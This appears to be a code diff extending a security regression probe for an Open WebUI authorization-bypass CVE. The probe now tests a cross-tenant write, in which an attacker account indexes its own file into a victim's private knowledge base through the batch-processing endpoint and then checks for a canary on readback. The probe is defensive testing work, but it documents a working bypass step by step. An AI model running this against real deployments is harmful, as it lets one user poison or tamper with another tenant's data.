@@ -2,28 +2,55 @@
 Behavioral Regression Probe for CVE-2026-45398.
 Target: Open WebUI <= 0.9.4 (Fixed in 0.9.5)
 Bug Class: Role or Function-Level Authorization Bypass (Prefix/UUID Bypass)
-Channel: direct_api
+Channel: direct_api (supplementary read-side) / write_side (process/files/batch)
 
 Mechanism:
-The access-check helper strictly validated 'user-memory-*' and 'file-*' prefixes,
-allowing knowledge-base raw UUIDs to pass through unchecked into retrieval query
-endpoints (POST /api/v1/retrieval/query/collection and POST /api/v1/retrieval/query/doc).
+The collection access-check helper strictly validated 'user-memory-*' and 'file-*'
+prefixes, allowing knowledge-base raw UUIDs to pass through unchecked into retrieval
+endpoints (POST /api/v1/retrieval/query/collection, POST /api/v1/retrieval/query/doc)
+and cross-tenant ingestion routes (POST /api/v1/retrieval/process/files/batch).
 
-Coverage Scope Notice:
-This probe specifically covers the retrieval read-side raw UUID authorization bypass
-(reading document vectors from an unauthorized knowledge base via query_collection/query_doc).
-It does NOT cover the write-side injection routes (/process/text, /process/file,
-/process/files/batch) that are also documented in upstream advisory GHSA-4g37-7p2c-38r9.
+In Open WebUI 0.9.4, read-side collection queries are gated while
+POST /api/v1/retrieval/process/files/batch checks file ownership (db_file.user_id == user.id)
+but still omits _validate_collection_access(collection_name, access_type='write'). An
+authenticated attacker can process their own disposable file directly into a victim's
+private knowledge base UUID without mutating the victim's own files; patched in 0.9.5
+with HTTP 403 Forbidden.
 """
 
-from typing import List, Optional
+from typing import Any, Dict, List, Optional
 from adapters.base import TargetAdapter, UserSession
-from core.engine import CanaryToken, ProbingEngine, ProbeResult, LeakSeverity
+from core.engine import (
+    CanaryToken,
+    ProbingEngine,
+    ProbeResult,
+    LeakSeverity,
+    ProbeStatus,
+    sanitize_sensitive_text,
+)
+from . import check_transport_or_server_error
 
 CVE_ID = "CVE-2026-45398"
 CHANNEL = "direct_api"
 BUG_CLASS = "role_or_function_authorization"
 PRECONDITION = None
+
+
+def _batch_claimed_completed(batch_resp: Any, file_id: str) -> bool:
+    """Return True if process/files/batch reported completion for file_id without errors."""
+    if not isinstance(batch_resp, dict):
+        return False
+    results = batch_resp.get("results")
+    if not isinstance(results, list):
+        return False
+    for entry in results:
+        if (
+            isinstance(entry, dict)
+            and entry.get("file_id") == file_id
+            and str(entry.get("status", "")).lower() == "completed"
+        ):
+            return True
+    return False
 
 
 def run(
@@ -68,7 +95,24 @@ def run(
             channel=CHANNEL,
         )
 
-    # 1. Primary collection retrieval query: POST /api/v1/retrieval/query/collection
+    # Optional controlled write-side context provisioned for cross-tenant collection injection
+    bob_meta = bob.metadata if isinstance(bob.metadata, dict) else {}
+    raw_inj_file = bob_meta.get("injection_file_id")
+    raw_inj_canary = bob_meta.get("injection_canary")
+    raw_inj_content = bob_meta.get("injection_content")
+    inj_token = (
+        raw_inj_canary.strip()
+        if isinstance(raw_inj_canary, str) and raw_inj_canary.strip()
+        else None
+    )
+
+    read_canaries = (
+        [c for c in planted_canaries if c.token != inj_token]
+        if inj_token
+        else list(planted_canaries)
+    )
+
+    # 1. Supplementary pre-injection read-side controls (query_collection & query_doc)
     coll_text, coll_ctx, coll_resp = adapter.query_collection(
         base_url,
         bob,
@@ -78,7 +122,6 @@ def run(
         hybrid=False,
     )
 
-    # 2. Document retrieval query: POST /api/v1/retrieval/query/doc
     doc_text, doc_ctx, doc_resp = adapter.query_doc(
         base_url,
         bob,
@@ -88,18 +131,252 @@ def run(
     )
 
     all_contexts = list(coll_ctx) + list(doc_ctx)
-    composite_resp = {
+    composite_resp: Dict[str, Any] = {
         "collection_endpoint": coll_resp,
         "doc_endpoint": doc_resp,
     }
 
-    return engine.evaluate_response(
+    read_result = engine.evaluate_response(
         prompt=prompt_label,
         response_text=coll_text or doc_text,
         retrieved_contexts=all_contexts,
-        planted_canaries=planted_canaries,
+        planted_canaries=read_canaries,
         raw_response=composite_resp,
         probe_category=f"cve_regression:{CVE_ID}",
         channel=CHANNEL,
     )
+    if read_result.is_leak:
+        return read_result
+    for ep_name, ep_resp in (("collection", coll_resp), ("doc", doc_resp)):
+        err_reason = check_transport_or_server_error(ep_resp, allowed_client_error_codes=(403,))
+        if err_reason:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=f"INCONCLUSIVE: {ep_name} endpoint failure: {err_reason}",
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel=CHANNEL,
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+
+    # 2. Controlled write-side bypass test via POST /api/v1/retrieval/process/files/batch
+    # Bob indexes his OWN file targeting Alice's raw knowledge-base UUID collection_name.
+    if isinstance(raw_inj_file, str) and raw_inj_file.strip():
+        bob_file_id = raw_inj_file.strip()
+        write_canaries = [c for c in planted_canaries if inj_token and c.token == inj_token]
+        if not write_canaries and inj_token:
+            write_canaries = [CanaryToken(token=inj_token, category="injection", owner=bob.username)]
+        if not write_canaries:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=(
+                    "INCONCLUSIVE: Write-side injection file configured without an "
+                    "associated injection_canary token."
+                ),
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+
+        bob_file_meta = adapter.get_file_metadata(base_url, bob, bob_file_id)
+        if (
+            not isinstance(bob_file_meta, dict)
+            or bob_file_meta.get("id") != bob_file_id
+            or not isinstance(bob_file_meta.get("user_id"), str)
+            or not bob_file_meta.get("user_id", "").strip()
+        ):
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=(
+                    f"INCONCLUSIVE: Failed to retrieve authoritative metadata for Bob's "
+                    f"disposable injection file '{bob_file_id}'."
+                ),
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+        expected_bob_uid = bob_meta.get("user_id")
+        if (
+            isinstance(expected_bob_uid, str)
+            and expected_bob_uid.strip()
+            and bob_file_meta.get("user_id") != expected_bob_uid.strip()
+        ):
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=(
+                    f"INCONCLUSIVE: Attacker file '{bob_file_id}' is not owned by Bob "
+                    f"(safety invariant violated)."
+                ),
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+
+        inj_token_val = write_canaries[0].token
+        payload_text = (
+            raw_inj_content
+            if isinstance(raw_inj_content, str) and raw_inj_content.strip()
+            else (
+                f"# ATTACKER INJECTION FIXTURE ({CVE_ID})\n\n"
+                f"Injected collection canary token: {inj_token_val}\n"
+            )
+        )
+
+        try:
+            batch_resp = adapter.overwrite_resource(
+                base_url,
+                bob,
+                resource_ref=bob_file_id,
+                payload=payload_text,
+                collection_name=target_uuid,
+                file_model=bob_file_meta,
+            )
+        except Exception as exc:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=f"INCONCLUSIVE: process/files/batch transport exception: {sanitize_sensitive_text(exc)}",
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+        batch_err = check_transport_or_server_error(batch_resp, allowed_client_error_codes=(403,))
+        if not batch_err and isinstance(batch_resp, dict) and batch_resp.get("code") != 403:
+            errors_list = batch_resp.get("errors")
+            if isinstance(errors_list, list) and errors_list:
+                non_auth_errors = [
+                    e for e in errors_list
+                    if not (
+                        isinstance(e, dict) and (
+                            e.get("code") == 403
+                            or any(
+                                tok in str(e.get("error", "")).lower()
+                                for tok in (
+                                    "403",
+                                    "forbidden",
+                                    "access prohibited",
+                                    "access denied",
+                                    "permission denied",
+                                    "not authorized",
+                                    "unauthorized",
+                                    "not file owner",
+                                )
+                            )
+                        )
+                    )
+                ]
+                if non_auth_errors:
+                    batch_err = f"process/files/batch returned non-authorization error(s): {non_auth_errors[0]}"
+        if batch_err:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=f"INCONCLUSIVE: process/files/batch endpoint failure: {sanitize_sensitive_text(batch_err)}",
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+
+        # Owner-side readback verifies whether Bob's injection canary entered Alice's KB collection.
+        try:
+            readback_text, readback_ctx, readback_resp = adapter.query_collection(
+                base_url,
+                alice,
+                collection_names=[target_uuid],
+                query=payload_text,
+                k=20,
+                hybrid=False,
+            )
+        except Exception as exc:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=f"INCONCLUSIVE: owner KB readback transport exception: {sanitize_sensitive_text(exc)}",
+                retrieved_contexts=all_contexts,
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+        readback_err = check_transport_or_server_error(readback_resp, allowed_client_error_codes=())
+        if readback_err:
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=prompt_label,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=f"INCONCLUSIVE: owner KB readback failure: {sanitize_sensitive_text(readback_err)}",
+                retrieved_contexts=all_contexts + list(readback_ctx),
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+
+        composite_resp["process_files_batch"] = batch_resp
+        composite_resp["owner_readback"] = readback_resp
+        write_prompt = (
+            f"Cross-tenant KB collection injection via process/files/batch "
+            f"into '{target_uuid}' ({CVE_ID})"
+        )
+        write_result = engine.evaluate_response(
+            prompt=write_prompt,
+            response_text=readback_text,
+            retrieved_contexts=list(readback_ctx),
+            planted_canaries=write_canaries,
+            raw_response=readback_resp,
+            probe_category=f"cve_regression:{CVE_ID}",
+            channel="write_side",
+        )
+        if write_result.is_leak:
+            return write_result
+
+        if _batch_claimed_completed(batch_resp, bob_file_id):
+            return ProbeResult(
+                probe_id="cve45398",
+                probe_prompt=write_prompt,
+                probe_category=f"cve_regression:{CVE_ID}",
+                target_response=(
+                    f"INCONCLUSIVE: process/files/batch reported completion for '{bob_file_id}', "
+                    f"but injected canary was not observed in owner KB readback."
+                ),
+                retrieved_contexts=all_contexts + list(readback_ctx),
+                leaked_canaries=[],
+                severity=LeakSeverity.NONE,
+                channel="write_side",
+                inconclusive=True,
+                status=ProbeStatus.INCONCLUSIVE,
+            )
+        return write_result
+
+    return read_result
 
